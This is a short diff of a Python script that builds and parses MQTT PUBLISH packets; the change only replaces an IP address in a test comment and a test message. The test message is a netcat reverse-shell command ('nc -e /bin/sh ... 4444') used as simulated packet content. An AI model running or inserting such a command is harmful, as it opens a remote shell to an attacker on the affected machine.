@@ -51,11 +51,11 @@ def parse_publish(packet):
         print(f"Error: {e}")
         return None
 
-# Test with simulated packet (QoS 1, Topic: test/commands, Message: nc -e /bin/sh 192.168.8.135 4444)
+# Test with simulated packet (QoS 1, Topic: test/commands, Message: nc -e /bin/sh 192.0.2.10 4444)
 # Raw bytes roughly: 0x32 (PUBLISH, QoS 1) + Length + Topic Len + Topic + Packet ID + Message
 # Let's construct a valid packet
 topic = "test/commands"
-message = "nc -e /bin/sh 192.168.8.135 4444"
+message = "nc -e /bin/sh 192.0.2.10 4444"
 packet_id = b'\x00\x01'
 
 topic_bytes = topic.encode('utf-8')
